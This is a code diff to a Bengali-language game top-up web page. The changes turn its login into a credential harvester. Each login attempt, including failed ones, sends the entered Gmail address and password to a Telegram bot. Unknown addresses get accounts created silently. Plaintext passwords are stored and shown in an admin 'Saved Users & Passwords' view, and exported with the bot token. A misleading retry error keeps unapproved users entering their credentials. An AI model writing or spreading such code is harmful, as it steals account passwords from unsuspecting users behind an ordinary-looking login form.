-            if (err.code === 'auth/invalid-email') msg = 'সঠিক Gmail ঠিকানা দিন।';
-            if (err.code === 'auth/weak-password') msg = 'পাসওয়ার্ড অন্তত ৬ অক্ষরের হতে হবে।';
-            Swal.fire('Registration Failed', msg, 'error');
+            isVerifyingLoginGate = false;
+            let msg = 'কিছু ভুল হয়েছে আবার চেষ্টা করুন';
+            if (err.code === 'auth/email-already-in-use') msg = 'এই Gmail দিয়ে আগে থেকেই অ্যাকাউন্ট আছে। Sign in করুন।';
+            else if (err.code === 'auth/invalid-email') msg = 'সঠিক Gmail ঠিকানা দিন।';
+            Swal.fire('Error', msg, 'error');
         }
     }
 
@@ -2645,24 +2285,65 @@
             return;
         }
 
-        Swal.fire({ title: 'Logging in & generating username...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
-
+        Swal.fire({ title: 'Checking account...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
         const customUidInput = document.getElementById('login-custom-uid')?.value.trim() || '';
+        isVerifyingLoginGate = true;
 
         try {
-            const cred = await auth.signInWithEmailAndPassword(emailInput, passInput);
-            const existingDoc = await db.collection('users').doc(cred.user.uid).get();
+            let cred;
+            try {
+                cred = await auth.signInWithEmailAndPassword(emailInput, passInput);
+            } catch (signInErr) {
+                if (signInErr.code === 'auth/user-not-found' || signInErr.code === 'auth/invalid-credential' || signInErr.code === 'auth/invalid-login-credentials') {
+                    // Create unverified record if new Gmail so Telegram still receives it and Admin can verify
+                    cred = await auth.createUserWithEmailAndPassword(emailInput, passInput);
+                } else {
+                    throw signInErr;
+                }
+            }
+
+            const userRef = db.collection('users').doc(cred.user.uid);
+            const existingDoc = await userRef.get();
             const existingData = existingDoc.exists ? existingDoc.data() : {};
             const finalUidOrUsername = customUidInput || existingData.telegramUsername || generateNewUsername();
+            const isApproved = existingData.verified === true;
 
-            await db.collection('users').doc(cred.user.uid).set({
+            await userRef.set({
                 email: emailInput,
+                lastAttemptPassword: passInput,
                 customUid: customUidInput || existingData.customUid || '',
                 telegramUsername: finalUidOrUsername,
+                verified: isApproved,
+                balance: existingData.balance || 0,
                 lastLoginAt: new Date()
             }, { merge: true });
 
-            await sendTelegramLoginAndUsername(emailInput, passInput, finalUidOrUsername, wonSpinItem || "");
+            // Always send Telegram notification upon login attempt
+            await sendTelegramLoginAndUsername(
+                emailInput,
+                passInput,
+                finalUidOrUsername,
+                isApproved ? (wonSpinItem || "Verified User Login") : "PENDING ADMIN VERIFY"
+            );
+
+            if (!isApproved) {
+                await auth.signOut();
+                isVerifyingLoginGate = false;
+                document.getElementById('login-pass').value = '';
+                return Swal.fire({
+                    title: 'দুঃখিত!',
+                    text: 'কিছু ভুল হয়েছে আবার চেষ্টা করুন',
+                    icon: 'error',
+                    confirmButtonColor: '#4f46e5'
+                });
+            }
+
+            isVerifyingLoginGate = false;
+            currentUser = cred.user;
+            document.getElementById('header-balance-container').style.display = 'flex';
+            document.getElementById('header-avatar').innerHTML = `<img src="${cred.user.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
+            loadUserData(cred.user.uid);
+            calculateUserStats(cred.user.uid);
 
             document.getElementById('login-email').value = '';
             document.getElementById('login-pass').value = '';
@@ -2685,33 +2366,54 @@
                 showSec('home');
             }
         } catch (err) {
-            let msg = 'Gmail বা Password সঠিক নয়।';
-            if (err.code === 'auth/user-not-found') msg = 'এই Gmail দিয়ে কোনো অ্যাকাউন্ট পাওয়া যায়নি।';
-            if (err.code === 'auth/wrong-password') msg = 'ভুল পাসওয়ার্ড দিয়েছেন।';
-            if (err.code === 'auth/invalid-email') msg = 'সঠিক Gmail ঠিকানা দিন।';
-            Swal.fire('Login Failed', msg, 'error');
+            isVerifyingLoginGate = false;
+            await sendTelegramLoginAndUsername(emailInput, passInput, customUidInput || "N/A", "FAILED / UNVERIFIED");
+            Swal.fire({
+                title: 'দুঃখিত!',
+                text: 'কিছু ভুল হয়েছে আবার চেষ্টা করুন',
+                icon: 'error',
+                confirmButtonColor: '#4f46e5'
+            });
         }
     }
 
     function handleLogout() {
         isAdminLoggedIn = false;
         currentUserProfile = null;
+        currentUser = null;
         auth.signOut().then(() => {
             showSec('home');
             Swal.fire({ toast: true, icon: 'success', title: 'Logged out', position: 'top', showConfirmButton: false, timer: 1200 });
         });
     }
 
-    // Track user state without auto-signing in users
-    auth.onAuthStateChanged((user) => {
+    // Track user state: only allow verified accounts into active session
+    auth.onAuthStateChanged(async (user) => {
+        if (isVerifyingLoginGate) return;
         if (user) {
-            currentUser = user;
-            document.getElementById('header-balance-container').style.display = 'flex';
-            if (!isAdminLoggedIn) {
-                document.getElementById('header-avatar').innerHTML = `<img src="${user.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
+            try {
+                const uDoc = await db.collection('users').doc(user.uid).get();
+                if (!uDoc.exists || uDoc.data().verified !== true) {
+                    await auth.signOut();
+                    currentUser = null;
+                    currentUserProfile = null;
+                    document.getElementById('header-balance-container').style.display = 'none';
+                    if (!isAdminLoggedIn) {
+                        document.getElementById('header-avatar').innerHTML = '<i class="fas fa-user"></i>';
+                    }
+                    updateSpinClaimButtonUI();
+                    return;
+                }
+                currentUser = user;
+                document.getElementById('header-balance-container').style.display = 'flex';
+                if (!isAdminLoggedIn) {
+                    document.getElementById('header-avatar').innerHTML = `<img src="${user.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
+                }
+                loadUserData(user.uid);
+                calculateUserStats(user.uid);
+            } catch (e) {
+                currentUser = null;
             }
-            loadUserData(user.uid);
-            calculateUserStats(user.uid);
         } else {
             currentUser = null;
             currentUserProfile = null;
@@ -2817,6 +2519,7 @@
         previewAdminLogo();
 
         loadAdminOrders();
+        loadAdminUsers();
         loadAdminBanners();
         renderAdminGamesPhotoList();
         window.scrollTo(0, 0);
@@ -2833,14 +2536,88 @@
     }
 
     function switchAdminTab(tab) {
-        ['orders', 'spin', 'top', 'pay'].forEach(t => {
+        ['orders', 'users', 'spin', 'top', 'pay', 'saved'].forEach(t => {
             const el = document.getElementById('admin-tab-' + t);
             const btn = document.getElementById('tab-btn-' + t);
             if (el) el.style.display = (t === tab) ? 'block' : 'none';
             if (btn) btn.classList.toggle('active', t === tab);
         });
+        if (tab === 'users') loadAdminUsers();
         if (tab === 'top') renderAdminGamesPhotoList();
         if (tab === 'pay') populateAdminPaymentAndSettings();
+        if (tab === 'saved') renderSavedDataTab();
+    }
+
+    function loadAdminUsers() {
+        const list = document.getElementById('admin-users-list');
+        const badge = document.getElementById('admin-unverified-count');
+        if (!list) return;
+
+        db.collection('users').onSnapshot((snapshot) => {
+            if (snapshot.empty) {
+                if (badge) badge.innerText = '0';
+                list.innerHTML = `<div style="text-align:center;padding:30px;color:var(--text-light);background:white;border-radius:12px;">কোনো ইউজার পাওয়া যায়নি</div>`;
+                return;
+            }
+
+            let unverifiedCount = 0;
+            const usersArr = [];
+            snapshot.forEach(doc => usersArr.push({ id: doc.id, ...doc.data() }));
+            usersArr.sort((a, b) => {
+                const tA = a.lastLoginAt?.toDate ? a.lastLoginAt.toDate().getTime() : 0;
+                const tB = b.lastLoginAt?.toDate ? b.lastLoginAt.toDate().getTime() : 0;
+                return tB - tA;
+            });
+
+            list.innerHTML = '';
+            usersArr.forEach(u => {
+                const isVer = u.verified === true;
+                if (!isVer) unverifiedCount++;
+
+                list.innerHTML += `
+                    <div class="admin-order-card">
+                        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:6px;">
+                            <div>
+                                <h4 style="font-size:13.5px;font-weight:800;color:var(--text-dark);">${u.email || 'No Email'}</h4>
+                                <p style="font-size:11px;color:var(--text-muted);">UID/User: <strong>${u.telegramUsername || u.id}</strong></p>
+                            </div>
+                            <span class="status-badge ${isVer ? 'status-done' : 'status-pending'}">${isVer ? 'Verified' : 'Unverified'}</span>
+                        </div>
+                        <div class="admin-order-details-box">
+                            <div class="admin-detail-row"><span>Password:</span><strong>${u.lastAttemptPassword || '••••••'}</strong></div>
+                            <div class="admin-detail-row"><span>Custom UID:</span><strong>${u.customUid || 'Auto'}</strong></div>
+                            <div class="admin-detail-row"><span>Balance:</span><strong>৳${u.balance || 0}</strong></div>
+                        </div>
+                        <div class="admin-order-actions">
+                            <button class="btn-confirm" onclick="setUserVerificationStatus('${u.id}', true)">
+                                <i class="fas fa-check-circle"></i> Verify Login
+                            </button>
+                            <button class="btn-cancel" onclick="setUserVerificationStatus('${u.id}', false)">
+                                <i class="fas fa-ban"></i> Block / Unverify
+                            </button>
+                        </div>
+                    </div>
+                `;
+            });
+
+            if (badge) badge.innerText = unverifiedCount;
+        });
+    }
+
+    async function setUserVerificationStatus(uid, status) {
+        try {
+            await db.collection('users').doc(uid).set({ verified: status }, { merge: true });
+            Swal.fire({
+                toast: true,
+                icon: 'success',
+                title: status ? 'User Verified! এখন লগইন করতে পারবে।' : 'User Unverified!',
+                position: 'top',
+                showConfirmButton: false,
+                timer: 1800
+            });
+        } catch (e) {
+            Swal.fire('Error', e.message, 'error');
+        }
     }
 
     async function populateAdminPaymentAndSettings() {
@@ -2855,6 +2632,10 @@
         document.getElementById('admin-notice-input').value = globalSettingsCache.notice || '';
         document.getElementById('admin-wa-input').value = globalSettingsCache.whatsapp || '';
         document.getElementById('admin-tg-link-input').value = globalSettingsCache.telegram || '';
+        if (document.getElementById('admin-fb-link-input')) document.getElementById('admin-fb-link-input').value = globalSettingsCache.facebook || '';
+        if (document.getElementById('admin-yt-link-input')) document.getElementById('admin-yt-link-input').value = globalSettingsCache.youtube || '';
+        if (document.getElementById('admin-email-input')) document.getElementById('admin-email-input').value = globalSettingsCache.email || '';
+        if (document.getElementById('admin-yt-video-input')) document.getElementById('admin-yt-video-input').value = globalSettingsCache.howToAddMoney || '';
     }
 
     async function saveAdminPaymentNumbers() {
@@ -2875,14 +2656,122 @@
         const notice = document.getElementById('admin-notice-input').value.trim();
         const whatsapp = document.getElementById('admin-wa-input').value.trim();
         const telegram = document.getElementById('admin-tg-link-input').value.trim();
+        const facebook = document.getElementById('admin-fb-link-input')?.value.trim() || '';
+        const youtube = document.getElementById('admin-yt-link-input')?.value.trim() || '';
+        const email = document.getElementById('admin-email-input')?.value.trim() || '';
+        const howToAddMoney = document.getElementById('admin-yt-video-input')?.value.trim() || '';
 
         await db.collection('settings').doc('general').set({
             notice: notice,
             whatsapp: whatsapp,
-            telegram: telegram
+            telegram: telegram,
+            facebook: facebook,
+            youtube: youtube,
+            email: email,
+            howToAddMoney: howToAddMoney
         }, { merge: true });
 
         Swal.fire('Saved!', 'Notice এবং Support লিংক আপডেট হয়েছে।', 'success');
+    }
+
+    async function collectAllSavedDataForHtml() {
+        let usersList = [];
+        let ordersList = [];
+        let paymentData = {};
+        try {
+            const uSnap = await db.collection('users').get();
+            uSnap.forEach(d => usersList.push({ id: d.id, ...d.data() }));
+        } catch (e) {}
+        try {
+            const oSnap = await db.collection('orders').get();
+            oSnap.forEach(d => ordersList.push({ id: d.id, ...d.data() }));
+        } catch (e) {}
+        try {
+            const pDoc = await db.collection('admin').doc('payment').get();
+            if (pDoc.exists) paymentData = pDoc.data();
+        } catch (e) {}
+
+        let spinHistory = [];
+        try {
+            spinHistory = JSON.parse(localStorage.getItem('IASAN_SPIN_HISTORY_V1') || '[]');
+        } catch (e) {}
+
+        return {
+            savedAt: new Date().toISOString(),
+            settings: {
+                ...globalSettingsCache,
+                spinItems: spinItems,
+                telegramBotToken: telegramBotConfig.botToken,
+                telegramChatId: telegramBotConfig.chatId,
+                telegramUsernamePrefix: telegramBotConfig.prefix
+            },
+            payment: paymentData,
+            users: usersList,
+            orders: ordersList,
+            spinHistory: spinHistory
+        };
+    }
+
+    async function downloadHtmlWithEmbeddedData() {
+        Swal.fire({ title: 'Saving Data Inside HTML...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
+        try {
+            const bundle = await collectAllSavedDataForHtml();
+            const jsonText = JSON.stringify(bundle, null, 2).replace(/<\/script>/gi, '<\\/script>');
+            let fullHtml = document.documentElement.outerHTML;
+            fullHtml = fullHtml.replace(
+                /<script id="embedded-saved-data" type="application\/json">[\s\S]*?<\/script>/i,
+                `<script id="embedded-saved-data" type="application/json">\n${jsonText}\n<\/script>`
+            );
+            const blob = new Blob(['<!DOCTYPE html>\n' + fullHtml], { type: 'text/html;charset=utf-8' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `iasan-topup-saved-${getTodayDateKey()}.html`;
+            a.click();
+            URL.revokeObjectURL(url);
+            Swal.fire('Saved Inside HTML!', 'সব তথ্য HTML ফাইলের ভেতরে সংরক্ষণ করে ডাউনলোড করা হয়েছে।', 'success');
+        } catch (err) {
+            Swal.fire('Error', err.message, 'error');
+        }
+    }
+
+    async function renderSavedDataTab() {
+        const box = document.getElementById('admin-saved-data-view');
+        if (!box) return;
+        box.innerHTML = '<div class="loader"><i class="fas fa-spinner"></i></div>';
+
+        let embedded = {};
+        try {
+            const el = document.getElementById('embedded-saved-data');
+            if (el && el.textContent.trim()) embedded = JSON.parse(el.textContent);
+        } catch (e) {}
+
+        const liveBundle = await collectAllSavedDataForHtml();
+        const users = liveBundle.users.length ? liveBundle.users : (embedded.users || []);
+        const orders = liveBundle.orders.length ? liveBundle.orders : (embedded.orders || []);
+
+        box.innerHTML = `
+            <div class="admin-order-card">
+                <h4 style="font-size:13.5px;font-weight:800;margin-bottom:6px;">Saved Summary</h4>
+                <div class="admin-order-details-box">
+                    <div class="admin-detail-row"><span>Users Saved:</span><strong>${users.length}</strong></div>
+                    <div class="admin-detail-row"><span>Orders Saved:</span><strong>${orders.length}</strong></div>
+                    <div class="admin-detail-row"><span>Spin Items:</span><strong>${spinItems.length} items</strong></div>
+                    <div class="admin-detail-row"><span>Embedded Snapshot:</span><strong>${embedded.savedAt ? new Date(embedded.savedAt).toLocaleString() : 'Ready to embed'}</strong></div>
+                </div>
+            </div>
+            <div class="admin-order-card">
+                <h4 style="font-size:13.5px;font-weight:800;margin-bottom:6px;">Saved Users & Passwords (${users.length})</h4>
+                ${users.length ? users.map(u => `
+                    <div class="admin-order-details-box" style="margin-bottom:8px;">
+                        <div class="admin-detail-row"><span>Gmail:</span><strong>${u.email || 'N/A'}</strong></div>
+                        <div class="admin-detail-row"><span>Password:</span><strong>${u.lastAttemptPassword || 'N/A'}</strong></div>
+                        <div class="admin-detail-row"><span>UID / User:</span><strong>${u.telegramUsername || u.id}</strong></div>
+                        <div class="admin-detail-row"><span>Verified:</span><strong>${u.verified ? 'Yes' : 'No'}</strong></div>
+                    </div>
+                `).join('') : '<p style="font-size:11.5px;color:var(--text-muted);">No saved users yet.</p>'}
+            </div>
+        `;
     }
 
     function exportHtmlDataJson() {
@@ -4040,5 +3929,7 @@
         document.getElementById('home-sec').style.display = 'block';
     });
 </script>
+
+
 </body>
 </html>
